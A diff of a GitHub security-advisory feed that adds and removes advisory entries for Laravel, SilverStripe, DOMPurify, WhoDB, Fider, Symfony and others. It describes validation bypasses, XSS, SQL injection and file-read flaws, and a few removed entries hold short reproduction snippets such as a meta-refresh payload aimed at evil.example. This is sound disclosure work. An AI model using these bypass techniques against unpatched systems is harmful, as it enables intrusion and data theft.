@@ -1,12 +1,246 @@
 {
   "feed": "github-advisories",
   "source": "https://api.github.com/advisories?type=reviewed&per_page=100&sort=published&direction=desc",
-  "fetched_at": "2026-12-03T05:30:38+00:00",
+  "fetched_at": "2026-12-03T22:21:40+00:00",
   "window_days": 3,
   "window_start": "2026-12-01",
   "window_end": "2026-12-03",
   "count": 100,
   "items": [
+    {
+      "cve": "CVE-2026-88992",
+      "ghsa": "GHSA-c7hh-3mcg-3rjx",
+      "title": "silverstripe/userforms exposes restricted uploaded files through CSV export",
+      "description": "### Impact\nExporting user-defined form submissions to CSV gave the exporting user access to uploaded files that they did not have permission to view.\n\n### Reported by\nWill Frame (wpf.nz)",
+      "severity": "medium",
+      "published": "2026-12-03T22:05:47+00:00",
+      "link": "https://github.com/advisories/GHSA-c7hh-3mcg-3rjx"
+    },
+    {
+      "cve": null,
+      "ghsa": "GHSA-6ppq-9x26-5r92",
+      "title": "OTS Expire override allows creation of non-expiring secrets despite configured maximum TTL",
+      "description": "### Summary\n\nOTS allows clients to override the configured secret expiry through the `expire` query parameter on the secret creation endpoint. When a server is configured with a positive `SECRET_EXPIRY` value, sending `expire=0` bypasses the configured maximum TTL and creates a secret without an expiration time.\n\n### Impact\n\nAn unauthenticated remote attacker can create secrets that do not expire automatically, even when the instance operator configured a maximum secret lifetime through `SECRET_EXPIRY`.\n\nThis bypasses the configured retention policy for unread secrets. The secret is still removed when it is read successfully, but if it is never read, it can remain stored indefinitely.\n\nThe issue affects both Redis-backed and in-memory storage. In Redis, a zero expiration is passed to go-redis `Set`, which creates the key without an expiration. In the memory backend, zero duration similar",
+      "severity": "medium",
+      "published": "2026-12-03T21:32:59+00:00",
+      "link": "https://github.com/advisories/GHSA-6ppq-9x26-5r92"
+    },
+    {
+      "cve": null,
+      "ghsa": "GHSA-92r4-rpw3-7cwm",
+      "title": "OTS Redis storage backend allows non-atomic one-time secret retrieval under concurrent requests",
+      "description": "### Summary\n\nThe Redis storage backend performs secret retrieval and deletion as two separate operations (`GET` followed by `DEL`). Under highly concurrent access to the same secret ID, more than one request may read the secret before it is deleted. This can violate the intended one-time-read property for Redis-backed deployments.\n\n### Impact\n\nThis issue affects deployments using the Redis storage backend.\n\nThe issue is theoretically exploitable by racing multiple requests against the same secret ID. In local laboratory testing, concurrent requests can retrieve the same secret more than once because deletion is not atomic.\n\nIn real-world conditions, exploitation is not considered practical for confidentiality impact unless the attacker already knows the secret URL/ID and can precisely time requests within the very small interval between Redis `GET` and `DEL`, or can themselves issue conc",
+      "severity": "medium",
+      "published": "2026-12-03T21:31:42+00:00",
+      "link": "https://github.com/advisories/GHSA-92r4-rpw3-7cwm"
+    },
+    {
+      "cve": "CVE-2026-142644",
+      "ghsa": "GHSA-h84h-g58v-xg2h",
+      "title": "Laravel: Quadratic regex backtracking in the decimal validation rule can cause denial of service",
+      "description": "### Impact\n\nThe `decimal` validation rule counts decimal places with a regular expression that backtracks quadratically on certain input. A very long run of digits followed by an exponent (for example, a value ending in `e5`) passes the rule's `is_numeric()` check and then forces excessive regex backtracking before the match fails. Any application that validates a request field with the `decimal` rule is affected, with no non-default configuration. A single large request can consume several seconds of worker CPU, so a low rate of such requests can exhaust the PHP worker pool and cause denial of service.\n\n### Patches\n\nThe fix makes the regular expression's quantifiers possessive, which removes the backtracking without changing validation results. Fixes have been proposed for the 13.x and 12.x branches in https://github.com/laravel/framework/pull/62420 and https://github.com/laravel/framew",
+      "severity": "medium",
+      "published": "2026-12-03T21:08:03+00:00",
+      "link": "https://github.com/advisories/GHSA-h84h-g58v-xg2h"
+    },
+    {
+      "cve": "CVE-2026-142649",
+      "ghsa": "GHSA-h2hg-mfj4-rg7q",
+      "title": "Laravel: `in` / `Rule::in` validation rule bypass via loose comparison",
+      "description": "## Summary\n\nThe `in` validation rule (and `Rule::in`, and `not_in` via the same code) compares\nthe scalar input to the allowlist with a **non-strict** `in_array()`. PHP 8 then\ncompares numeric strings numerically, so many values that are **not literally in\nthe list** pass validation — including whitespace-padded, leading-zero,\nsigned, and scientific-notation forms, and an embedded newline. The value\nreturned by `validated()` / `valid()` is the **raw, un-canonicalized** input, so\nthe attacker-controlled bytes flow through to the application even though the\nrule was supposed to constrain them to a fixed set.\n\nThe array branch of the same method already compares as strings\n(`array_diff`), so this is an internal inconsistency, not intended behavior.\n\n## Impact\n\nAny allowlist of numeric values — feature flags (`in:0,1`), status codes,\nrole/tenant/enum IDs stored as integers may be bypassed wi",
+      "severity": "medium",
+      "published": "2026-12-03T18:54:45+00:00",
+      "link": "https://github.com/advisories/GHSA-h2hg-mfj4-rg7q"
+    },
+    {
+      "cve": "CVE-2026-142643",
+      "ghsa": "GHSA-wwq3-m3j5-wv66",
+      "title": "Laravel: Validation exists rule can be bypassed with integer or boolean input on MySQL/MariaDB",
+      "description": "### Impact\n\nThe `exists` and `unique` validation rules passed integer and boolean values from the request unchanged to the database query. On MySQL and MariaDB, comparing a string column with an integer casts the column to a number. As a result, JSON input such as `0`, `false` or `[0]` could satisfy a rule like `required|exists:invites,code` on a non-numeric string column without a valid value. An unauthenticated attacker who can submit JSON could bypass \"must reference an existing record\" checks. PostgreSQL and SQLite are not affected. Form-encoded input is always a string and is not affected.\n\n### Patches\n\n`DatabasePresenceVerifier` now compares integers and booleans as strings. The fixes are merged on the 13.x branch (https://github.com/laravel/framework/pull/62447) and the 12.x branch (https://github.com/laravel/framework/pull/62448).\n\n### Workarounds\n\nAdd the `string` rule (or `inte",
+      "severity": "medium",
+      "published": "2026-12-03T18:54:21+00:00",
+      "link": "https://github.com/advisories/GHSA-wwq3-m3j5-wv66"
+    },
+    {
+      "cve": "CVE-2026-142624",
+      "ghsa": "GHSA-f3ph-5p6j-34xr",
+      "title": " Laravel: Nested sometimes validation rules skipped when value is __missing__",
+      "description": "### Impact\n\nWhen an attribute is nested or uses a wildcard (for example `profile.age` or `items.*.quantity`) and is validated with the `sometimes` rule, submitting the literal string `__missing__` as its value causes the attribute to be treated as absent. All of its rules are skipped, the request passes validation, and the unvalidated value is returned by `validated()`. Applications may then store or process input that did not satisfy the declared rules. Top-level attributes and nested attributes without `sometimes` are not affected.\n\n### Patches\n\nThe issue is fixed in the 12.x branch & 13.x branch, released in v12.72.0 and v13.43.0.",
+      "severity": "medium",
+      "published": "2026-12-03T18:53:55+00:00",
+      "link": "https://github.com/advisories/GHSA-f3ph-5p6j-34xr"
+    },
+    {
+      "cve": "CVE-2026-142623",
+      "ghsa": "GHSA-cgwv-q695-mj8g",
+      "title": "Laravel: Unbounded $ref chain resolution in Illuminate\\JsonSchema\\Deserializer allows denial of service",
+      "description": "### Impact\n\n`Illuminate\\JsonSchema\\Deserializer` resolved chained local `$ref` pointers recursively without limiting the depth of the chain. Applications that pass attacker-influenced JSON Schema data to `JsonSchema::fromArray()` or `Deserializer::deserialize()` could be sent a crafted schema containing a long linear chain of `$ref` references. Resolving it consumes memory and CPU rapidly and can exhaust the PHP memory limit, terminating the worker process. Repeated requests can sustain the outage. Applications that only deserialize developer-defined schemas are not affected.\n\n### Patches\n\nThe fix limits the depth of chained `$ref` resolution and throws an `InvalidArgumentException` when the limit is exceeded. It has been merged into the 12.x branch: https://github.com/laravel/framework/pull/62498",
+      "severity": "medium",
+      "published": "2026-12-03T18:53:09+00:00",
+      "link": "https://github.com/advisories/GHSA-cgwv-q695-mj8g"
+    },
+    {
+      "cve": "CVE-2026-142642",
+      "ghsa": "GHSA-hv67-wfqj-w9xv",
+      "title": "Laravel: XSS via unescaped Stringable values in Blade component attribute bag",
+      "description": "### Impact\n\nBlade component attribute bags did not HTML-escape non-`Htmlable` object values, such as `Illuminate\\Support\\Stringable`, passed to `ComponentAttributeBag::merge()` or `prepends()`. Applications that place user-controlled `Stringable` values (for example, the result of `request()->string()`) into component attributes could allow an attacker to break out of the attribute and inject arbitrary attributes, such as event handlers. This results in cross-site scripting that runs in the origin of the application.\n\n### Patches\n\nThe fix escapes all attribute values except `null`, booleans and `Htmlable` instances, and also escapes values wrapped with `prepends()`. It was merged to the 12.x branch in https://github.com/laravel/framework/pull/62503.\n\n### Workarounds\n\nCast user-controlled values to plain strings, for example `request()->string('title')->toString()`, before passing them to",
+      "severity": "medium",
+      "published": "2026-12-03T18:52:18+00:00",
+      "link": "https://github.com/advisories/GHSA-hv67-wfqj-w9xv"
+    },
+    {
+      "cve": "CVE-2026-142641",
+      "ghsa": "GHSA-hxc4-wvjf-r59p",
+      "title": "Laravel: File validation bypass via empty input field colliding with an upload in Request::all()",
+      "description": "### Impact\n\nIn Laravel 13.x, `Request::all()` let a text input with the same name as an uploaded file take precedence over the file. If an attacker submitted an empty value alongside the file, request validation (including `FormRequest` validation) saw the empty value instead of the upload. Rules such as `nullable`, `image`, `mimes` and `max` were then skipped. Applications that validate an optional upload this way and then read it with `$request->file()` or `$request->hasFile()` could therefore store files that bypassed type and size validation.\n\n### Patches\n\nEmpty input values (`null`, empty string or empty array) no longer shadow a colliding uploaded file in `Request::all()`. This is fixed in laravel/framework 13.x by https://github.com/laravel/framework/pull/62521 and released in v13.43.0.",
+      "severity": "medium",
+      "published": "2026-12-03T18:50:55+00:00",
+      "link": "https://github.com/advisories/GHSA-hxc4-wvjf-r59p"
+    },
+    {
+      "cve": "CVE-2026-142638",
+      "ghsa": "GHSA-9966-43cq-4mpr",
+      "title": "Laravel: Unescaped bound attributes on Blade dynamic components that resolve to class-based components",
+      "description": "### Impact\n\nBlade's `<x-dynamic-component>` did not HTML-escape bound attributes (`:attr=\"$value\"`) when the target resolved to a class-based component. If user-controlled data was bound to an attribute that is not a constructor parameter and the component outputs `{{ $attributes }}`, the value could break out of the HTML attribute and lead to cross-site scripting (XSS). The same component rendered with its normal tag escaped the value correctly. Anonymous component targets were not affected.\n\n### Patches\n\nThe fix is merged on the 13.x and 12.x branches: https://github.com/laravel/framework/pull/62455 and https://github.com/laravel/framework/pull/62456. It has not been confirmed as released. Compiled views keep the previous behavior until they are recompiled, so run `php artisan view:clear` or `php artisan view:cache` after upgrading.",
+      "severity": "medium",
+      "published": "2026-12-03T18:45:06+00:00",
+      "link": "https://github.com/advisories/GHSA-9966-43cq-4mpr"
+    },
+    {
+      "cve": "CVE-2026-142648",
+      "ghsa": "GHSA-gvpq-g4gw-8p4x",
+      "title": "Laravel: Storage Signed URL Mode Confusion",
+      "description": "A temporary signed read URL for a private local-storage object can be replayed as a `PUT` upload to the same URL path. The route signature authenticates only the URL and query string, while the read/write mode is determined later from request input. \n\n### Impact\nThis vulnerability allows overwrite of files using a read-only temporary signed URL.\n\n### Patches\nPatched in [#61145](https://github.com/laravel/framework/pull/61145)",
+      "severity": "medium",
+      "published": "2026-12-03T18:42:12+00:00",
+      "link": "https://github.com/advisories/GHSA-gvpq-g4gw-8p4x"
+    },
+    {
+      "cve": "CVE-2026-142625",
+      "ghsa": "GHSA-cvfq-f547-rv2g",
+      "title": "Laravel: Denial of service in email validation via oversized Unicode domains",
+      "description": "### Impact\n\nApplications using the default Laravel email validation rule on untrusted input can be exposed to excessive CPU and memory consumption when validating oversized email addresses with specially crafted non-ASCII domains. The reported attack triggers expensive Unicode normalization during native IDN conversion when the PHP intl extension is enabled.\n\nAn unauthenticated attacker who can submit values to an endpoint using this rule may occupy PHP workers and degrade application availability. Exposure depends on application input limits and deployment configuration.\n\n### Patches\n\nLaravel Framework 12.72.0 and 13.43.0 reject email addresses longer than 254 bytes before invoking the email validator. Upgrade to a patched release in your maintenance line.\n\nThe Laravel-side mitigation was introduced in https://github.com/laravel/framework/pull/62347.\n\n### Workarounds\n\nEnsure oversized e",
+      "severity": "medium",
+      "published": "2026-12-03T18:20:42+00:00",
+      "link": "https://github.com/advisories/GHSA-cvfq-f547-rv2g"
+    },
+    {
+      "cve": "CVE-2026-142650",
+      "ghsa": "GHSA-hmj2-jgmw-v4m4",
+      "title": "Laravel: SQL Injection in Laravel PostgreSQL Query Grammar",
+      "description": "Laravel's PostgreSQL Query Grammar does not escape embedded single quotes in JSON path attributes when compiling non-raw Query Builder APIs.\n\nA user-influenced JSON path / identifier segment can break out of the single-quoted SQL string literal context used by PostgreSQL JSON operators. \n\n### Impact\nThis can lead to SQL structure injection and WHERE-condition manipulation when an application passes user-influenced JSON path input into affected Query Builder APIs.\n\n### Patches\n[#60923](https://github.com/laravel/framework/pull/60923) \n[#61192](https://github.com/laravel/framework/pull/61192)",
+      "severity": "medium",
+      "published": "2026-12-03T18:19:30+00:00",
+      "link": "https://github.com/advisories/GHSA-hmj2-jgmw-v4m4"
+    },
+    {
+      "cve": "CVE-2026-142635",
+      "ghsa": "GHSA-559m-v249-7qw2",
+      "title": "Laravel: IP Spoofing via Host Header in TrustProxies Middleware Forge/Vapor Auto-Detection",
+      "description": "### Summary\n\nOn applications with no trusted proxies configured, Laravel could treat a request as coming through a trusted Forge or Vapor proxy based on a header the visitor controls. An attacker could use this to fake their IP address and make an insecure request look like HTTPS.\n\nThis can let an attacker get around IP-based rate limits, such as login throttling, and IP allowlists. Only applications that haven't configured trusted proxies, and whose web server accepts any hostname, are affected.\n\n## Patch\n\n- Fixed in [#62484](https://github.com/laravel/framework/pull/62484)",
+      "severity": "medium",
+      "published": "2026-12-03T18:17:54+00:00",
+      "link": "https://github.com/advisories/GHSA-559m-v249-7qw2"
+    },
+    {
+      "cve": "CVE-2026-142626",
+      "ghsa": "GHSA-5xc4-gpwg-p8wq",
+      "title": "Laravel: Markdown secured encoding bypassed when Blade views are cached",
+      "description": "### Impact\n\nApplications that enable `Markdown::withSecuredEncoding()` to escape user-controlled data in Markdown mail and mail notifications may not get that protection when views have been precompiled with `php artisan view:cache` or `php artisan optimize`. The cached view, compiled with the default echo format, is reused when mail views are rendered, so the secured encoder never runs. An attacker who controls data included in an email, such as a user name, could inject Markdown links or remote images into the message, for example for phishing or tracking.\n\n### Patches\n\nThe issue is fixed by giving non-default echo formats their own compiled view file: https://github.com/laravel/framework/pull/61822\n\n### Workarounds\n\nNo verified workaround is available.",
+      "severity": "low",
+      "published": "2026-12-03T18:16:35+00:00",
+      "link": "https://github.com/advisories/GHSA-5xc4-gpwg-p8wq"
+    },
+    {
+      "cve": "CVE-2026-142634",
+      "ghsa": "GHSA-6pxv-c29g-cc5h",
+      "title": "Laravel: Eloquent mass-assignment guard bypass via attribute-name normalization mismatch",
+      "description": "### Impact\n\nEloquent's `$guarded` protection can be bypassed with an alternate spelling of a guarded attribute name, such as a hyphen or whitespace variant of `is_admin`. The guard check compared the raw key, while set-mutator resolution normalized it with `Str::studly()` or `Str::camel()`. Applications are affected when a model uses a `$guarded` blacklist, defines a set-mutator (classic or `Attribute`-based) on a guarded attribute, and mass-assigns untrusted input such as `$request->all()`. A remote client could then write protected attributes such as role or privilege flags.\n\n### Patches\n\nA fix has been merged to the 12.x branch in https://github.com/laravel/framework/pull/62499. It normalizes keys before comparing them against the guarded list.",
+      "severity": "medium",
+      "published": "2026-12-03T18:09:33+00:00",
+      "link": "https://github.com/advisories/GHSA-6pxv-c29g-cc5h"
+    },
+    {
+      "cve": "CVE-2026-142636",
+      "ghsa": "GHSA-vfxr-r8f8-gfmp",
+      "title": "Laravel: Sanctum guard can resolve the lowest-ID user when evaluated inside an eager-loaded Eloquent relation definition",
+      "description": "### Impact\n\nWhen an authenticated user is first resolved while Eloquent is initializing an eager-loaded relation, Eloquent's relation constraints are temporarily disabled. A lazy key-constrained lookup made during that window, such as Sanctum's token owner lookup, runs without its key restriction. The guard can then return the lowest-ID user (often an administrator) instead of the token's owner. This affects applications that call the guard inside a relation definition used with eager loading, for example in optional-authentication routes. A low-privilege token could then read that user's data, and the wrong user remains cached for the rest of the request. Routes where authentication middleware resolves the user first were not affected in testing.\n\n### Patches\n\nThe fix for the 12.x branch has been merged in https://github.com/laravel/framework/pull/62483, which keeps constraints enabled ",
+      "severity": "medium",
+      "published": "2026-12-03T18:08:58+00:00",
+      "link": "https://github.com/advisories/GHSA-vfxr-r8f8-gfmp"
+    },
+    {
+      "cve": "CVE-2026-140391",
+      "ghsa": "GHSA-qm7q-q8h9-jg8q",
+      "title": "DOMPurify: SAFE_FOR_TEMPLATES bypass: template expressions reassemble when sanitized output is reparsed (nested <form> and orphaned end tags)",
+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.17 returns strings that contain no `{{` or `}}`, but which turn into a live `{{…}}` expression as soon as the string is assigned to `innerHTML`. A template engine that then compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option, and the application uses it for its documented purpose. There are two independent variants.\n\nBoth variants reproduce on Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case and the \"expression split by a removed element\" case are still correctly scrubbed, so this is a gap in the existing protection, not a missing feature.\n\n### Details\n\n`SAFE_F",
+      "severity": "medium",
+      "published": "2026-12-03T18:07:54+00:00",
+      "link": "https://github.com/advisories/GHSA-qm7q-q8h9-jg8q"
+    },
+    {
+      "cve": "CVE-2026-142645",
+      "ghsa": "GHSA-v5ch-g375-82r6",
+      "title": "Laravel: Temporary signed URL expiration bypass",
+      "description": "### Impact\n\nWhen PHP's `max_input_vars` limit causes the `expires` query parameter to be dropped from the parsed query, Laravel's signed URL validation can still verify the signature against the raw query string. `signatureHasNotExpired()` then treats the URL as non-expiring, so an expired temporary signed URL may be accepted. Exploitation requires a request line long enough to exceed `max_input_vars`, which depends on server and proxy limits.\n\n### Patches\n\nThis issue has been patched in Laravel 12.72.0 and 13.41.0: https://github.com/laravel/framework/pull/62349. Users should upgrade to one of these versions or later.\n\n### Workarounds\n\n- Limit URL length at the web server. Default nginx and Apache settings already reject the long URL the attack needs.\n- If web server configuration is unavailable, add a middleware ahead of `signed` that returns an error when the raw query has more pairs ",
+      "severity": "medium",
+      "published": "2026-12-03T18:06:34+00:00",
+      "link": "https://github.com/advisories/GHSA-v5ch-g375-82r6"
+    },
+    {
+      "cve": "CVE-2026-142647",
+      "ghsa": "GHSA-6rv8-qj5v-p8ch",
+      "title": "Laravel: Temporary signed URL expiration bypass via unencoded numeric-keyed route parameters",
+      "description": "### Impact\n\nWhen an application passes attacker-influenced, numeric-keyed parameters (for example a request's query array) to `temporarySignedRoute()` or `signedRoute()`, and those parameters do not fill a route placeholder, Laravel appended their values to the query string without URL encoding. An attacker can use this to add a second `expires` field to the signed URL. The signature covers that field, but request parsing reads it as the authoritative value, so the signed URL is treated as never expiring. Exploitation requires the application to forward such input into signed URL generation.\n\n### Patches\n\nThis issue has been patched in Laravel 12.72.0 and 13.41.0, which URL-encode numeric-keyed query parameters: https://github.com/laravel/framework/pull/62401. Users should upgrade to one of these versions or later.\n\n### Workarounds\n\nDo not pass request-derived arrays to signed route gene",
+      "severity": "medium",
+      "published": "2026-12-03T18:00:58+00:00",
+      "link": "https://github.com/advisories/GHSA-6rv8-qj5v-p8ch"
+    },
+    {
+      "cve": "CVE-2026-142652",
+      "ghsa": "GHSA-96p7-33vc-xgf2",
+      "title": "Agenta: SQL injection in tracing full-text content filter",
+      "description": "### Impact\n\nThe full-text `content` filter used by the span query endpoint (`POST /api/spans/query`) inserted the user-supplied search term into the SQL query without parameter binding or escaping. A single quote in the search term ends the SQL string literal, and the rest of the term runs as SQL.\n\nAny authenticated user who can view spans in their own project can send this filter. The query runs against the tracing database, so an attacker can read tracing data from every project and every tenant, including other tenants' traces and spans. The attacker reads the data blind, for example through boolean or timing conditions.\n\nThe tracing data is stored in a separate Postgres database. Users, API keys and secrets are stored in a different database, and this query cannot reach them.\n\n### Affected code\n\n`api/oss/src/dbs/postgres/tracing/utils.py`, function `_handle_fts_field`.\n\n### Patches\n\n",
+      "severity": "high",
+      "published": "2026-12-03T17:59:37+00:00",
+      "link": "https://github.com/advisories/GHSA-96p7-33vc-xgf2"
+    },
+    {
+      "cve": "CVE-2026-142651",
+      "ghsa": "GHSA-2mwr-p8j5-rm33",
+      "title": "WhoDB: Unauthenticated host file read through forged profile trust",
+      "description": "## Summary\n\nWhoDB accepted a client-controlled `IsProfile` flag from legacy Bearer and `Token` cookie credentials. Setting this flag to `true` allowed an unauthenticated requester to pass arbitrary advanced MySQL connection options, including `allowAllFiles=true`, to `go-sql-driver/mysql`.\n\nAn attacker who can reach WhoDB and operate a MySQL server reachable from the WhoDB host can make the driver answer a `LOAD DATA LOCAL INFILE` request with a file from the WhoDB host. Files are limited to those readable by the WhoDB process, and their contents are sent to the attacker-controlled MySQL server.\n\nThis is a bypass of the trust boundary introduced while remediating CVE-2025-24787 / GHSA-c7w4-9wv8-7x7c. It has a distinct root cause and affected-version range, so it is tracked separately.\n\n## Affected path\n\nThe legacy credential middleware decoded attacker-supplied JSON directly into `Creden",
+      "severity": "high",
+      "published": "2026-12-03T17:52:26+00:00",
+      "link": "https://github.com/advisories/GHSA-2mwr-p8j5-rm33"
+    },
+    {
+      "cve": "CVE-2026-88991",
+      "ghsa": "GHSA-8f3c-h6mw-83ch",
+      "title": "silverstripe/userforms allows server-side template injection in email subjects",
+      "description": "### Impact\nThe email subject of a user-defined form email recipient was rendered as a template when the form was submitted. A CMS author who can edit user defined forms could use template code in this field to run code on the server.\n\n### Patches\nThis vulnerability has no commit of its own to resolve it. Instead, the fix for [SS-2026-001](https://www.silverstripe.org/download/security-releases/ss-2026-001) also fixes it.\n\n### Reported by\nJack Wallace from Bastion Security",
+      "severity": "high",
+      "published": "2026-12-03T17:41:03+00:00",
+      "link": "https://github.com/advisories/GHSA-8f3c-h6mw-83ch"
+    },
+    {
+      "cve": "CVE-2026-88990",
+      "ghsa": "GHSA-32cf-mp5x-gv7j",
+      "title": "symbiote/silverstripe-advancedworkflow allows server-side code execution through Notify Users email templates",
+      "description": "### Impact\nThe email template of an advanced workflow \"Notify Users\" action was rendered as a template when the action ran. A CMS user who can edit workflow definitions could use template code in this field to run code on the server.\n\n### Patches\nThis vulnerability has no commit of its own to resolve it. Instead, the fix for [SS-2026-002](https://www.silverstripe.org/download/security-releases/ss-2026-002) also fixes it.\n\n### Reported by\nJack Wallace from Bastion Security",
+      "severity": "high",
+      "published": "2026-12-03T17:32:34+00:00",
+      "link": "https://github.com/advisories/GHSA-32cf-mp5x-gv7j"
+    },
+    {
+      "cve": "CVE-2026-65840",
+      "ghsa": "GHSA-vxjw-gv4f-vq58",
+      "title": "Fider: Multi-tenant verification-key bypass enables cross-tenant account takeover",
+      "description": "## Summary\n\nIn multi-tenant mode (`HOST_MODE=multi`), an attacker can use an email verification key issued by Tenant A to authenticate as the same email address on Tenant B. This completely bypasses tenant isolation and allows unauthorized account takeover across tenants.\n\n**Single-host deployments (`HOST_MODE=single`, the default) are NOT affected.**\n\n## Affected Component\n\n`app/services/sqlstore/postgres/tenant.go:133` — `getVerificationByKey`\n\n## Vulnerability Details\n\nThe `getVerificationByKey` function queries the `email_verifications` table without filtering by `tenant_id`:\n\n```sql\n-- Vulnerable query (line 133)\nSELECT id, email, name, key, created_at, verified_at, expires_at, kind, user_id, attempts\nFROM email_verifications\nWHERE key = $1 AND kind = $2\nLIMIT 1\n```\n\nThe table's unique index is `(tenant_id, key)` — the same key can theoretically exist across tenants. Without the `te",
+      "severity": "critical",
+      "published": "2026-12-03T17:24:13+00:00",
+      "link": "https://github.com/advisories/GHSA-vxjw-gv4f-vq58"
+    },
     {
       "cve": "CVE-2026-140000",
       "ghsa": "GHSA-j7r2-xppq-m353",
@@ -672,240 +906,6 @@
       "severity": "low",
       "published": "2026-12-01T23:04:16+00:00",
       "link": "https://github.com/advisories/GHSA-5jff-8h8q-r5qx"
-    },
-    {
-      "cve": "CVE-2026-123746",
-      "ghsa": "GHSA-8f57-m8wj-x65w",
-      "title": "Symfony: Programmatic Logins Skip the checkPostAuth() Method of User Checkers",
-      "description": "### Description\n\n`Security::login()` and `UserAuthenticatorInterface::authenticateUser()` log a user in programmatically, for example after a password reset or after an email verification link. The fix for CVE-2024-50341 made `Security::login()` call the `checkPreAuth()` method of the user checker of the firewall. But neither method ran `checkPostAuth()`: this method runs on the `security.authentication.success` event, which `AuthenticatorManager::authenticateUser()` did not dispatch.\n\nAs a consequence, an account that a user checker rejects in `checkPostAuth()`, such as an expired account, was refused by form login and the other authenticators of the firewall, but could still be logged in through these methods.\n\nApplications are affected when they use a custom user checker that rejects users in `checkPostAuth()` and log users in programmatically. On 6.4 and up, the default user checker ",
-      "severity": "low",
-      "published": "2026-12-01T21:45:52+00:00",
-      "link": "https://github.com/advisories/GHSA-8f57-m8wj-x65w"
-    },
-    {
-      "cve": "CVE-2026-141530",
-      "ghsa": "GHSA-fccw-gx6q-mh6c",
-      "title": "Addressable pure IDNA implementation skips the nameprep bidi rule, so hosts under different domains can display identically",
-      "description": "### Impact\n\nNameprep, part of IDNA2003, requires a label with a right-to-left character to have no left-to-right characters, and to start and end with a right-to-left character (Section 6 of RFC 3491 and Section 6 of RFC 3454). Without the rule, two strings with the same characters in a different order can display identically. `Addressable::IDNA.to_unicode` in the pure-Ruby IDNA implementation, and so `Addressable::URI#display_uri`, doesn't apply the rule, so it decodes labels that break it. The native implementation, which uses libidn, applies the rule and isn't affected.\n\nWhen a label is next to a right-to-left label, the bidirectional algorithm can display its digits or letters on the other side of the dot between them. A label that breaks the rule lets an attacker choose which side they end up on, so a host under a domain the attacker controls can display identically to a host under ",
-      "severity": "low",
-      "published": "2026-12-01T21:44:23+00:00",
-      "link": "https://github.com/advisories/GHSA-fccw-gx6q-mh6c"
-    },
-    {
-      "cve": "CVE-2026-121949",
-      "ghsa": "GHSA-q8jq-xrf4-v5j8",
-      "title": "Symfony: HtmlSanitizer Does Not URL-Sanitize srcset and imagesrcset Leading to Media Scheme and Host Allow-List Bypass",
-      "description": "### Description\n\n`W3CReference::ATTRIBUTES` marks `srcset` and `imagesrcset` as allowed attributes, but `UrlAttributeSanitizer::getSupportedAttributes()` does not list them, so no URL sanitizer is registered for either. The DOM visitor preserves an attribute value verbatim when no sanitizer handles it, so attacker-controlled responsive-image URL lists survive unchanged and the media scheme and host allow-lists are bypassed. The fixes for CVE-2026-45753 and CVE-2026-48761 extended the same attribute list but did not cover these two attributes.\n\nThe same policy correctly drops the equivalent `img[src]` value, so this is not a configuration mistake but a missing sanitizer for two browser-active URL attributes.\n\n```php\n$config = (new HtmlSanitizerConfig())->allowSafeElements()\n    ->allowMediaSchemes(['https'])->allowMediaHosts(['trusted.example']);\n$sanitizer = new HtmlSanitizer($config);\n\n",
-      "severity": "low",
-      "published": "2026-12-01T21:33:51+00:00",
-      "link": "https://github.com/advisories/GHSA-q8jq-xrf4-v5j8"
-    },
-    {
-      "cve": "CVE-2026-118517",
-      "ghsa": "GHSA-c76g-9c4c-gxrw",
-      "title": "Symfony: HtmlSanitizer allowLinkHosts() / allowMediaHosts() Bypass via URLs Without a Well-Formed Authority: Incomplete Fix for CVE-2026-45066",
-      "description": "### Description\n\n`UrlSanitizer` parses URLs with `league/uri`, which follows RFC 3986. For a special scheme written with no authority slashes, such as `http:evil.example`, RFC 3986 yields scheme `http`, host `null` and path `evil.example`. The sanitizer then skips the host allow-list check because the host is null, and with `allowRelativeLinks(true)` it also waives the rejection of hostless URLs, so the URL is kept. Browsers parse the same string per the WHATWG URL standard. There, `//` is optional when the scheme differs from the scheme of the page. The authority is then `evil.example`, and navigation goes to `http://evil.example/`. With the scheme of the page, as `https:evil.example` on an https page, browsers read a relative path instead. So on an https site, the attacker uses `http:`.\n\nThe guard added for CVE-2026-45066 rejects the one-slash and three-slash spellings but not the zero",
-      "severity": "low",
-      "published": "2026-12-01T21:31:08+00:00",
-      "link": "https://github.com/advisories/GHSA-c76g-9c4c-gxrw"
-    },
-    {
-      "cve": "CVE-2026-121373",
-      "ghsa": "GHSA-wm2w-4mgj-vw33",
-      "title": "Symfony: HtmlSanitizer MetaRefreshAttributeSanitizer Matches Only a Narrow Subset of the Browser Refresh Grammar: Incomplete Fix for CVE-2026-48761",
-      "description": "### Description\n\nThe `MetaRefreshAttributeSanitizer` introduced for CVE-2026-48761 sanitizes the refresh URL only when the `content` attribute matches:\n\n```php\n/^(\\s*\\d+\\s*[;,]\\s*url\\s*=\\s*)([\"\\']?)(.+?)\\2(\\s*)$/i\n```\n\nThe browser grammar, the WHATWG shared declarative refresh steps, is broader: the separator after the time may be ASCII whitespace alone, with no `;` or `,`, and the `url=` keyword is optional. Directives the browser honours but the regex misses are **returned unchanged**, so the attacker URL skips `UrlSanitizer` entirely and both `allowLinkSchemes` and `allowLinkHosts` are defeated for the refresh navigation.\n\n```php\n$c = (new HtmlSanitizerConfig())->allowStaticElements()->allowLinkHosts(['trusted.example']);\n$s = new HtmlSanitizer($c);\n\n$s->sanitizeFor('head', '<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/\">');\n// <meta http-equiv=\"refresh\" />, correct\n",
-      "severity": "medium",
-      "published": "2026-12-01T21:30:04+00:00",
-      "link": "https://github.com/advisories/GHSA-wm2w-4mgj-vw33"
-    },
-    {
-      "cve": "CVE-2026-118513",
-      "ghsa": "GHSA-5w3m-mfwg-9f8r",
-      "title": "Symfony: X509Authenticator and X509AuthenticationListener Read Escaped RFC 2253 Commas and Bare Slashes Inside a DN Value as RDN Boundaries",
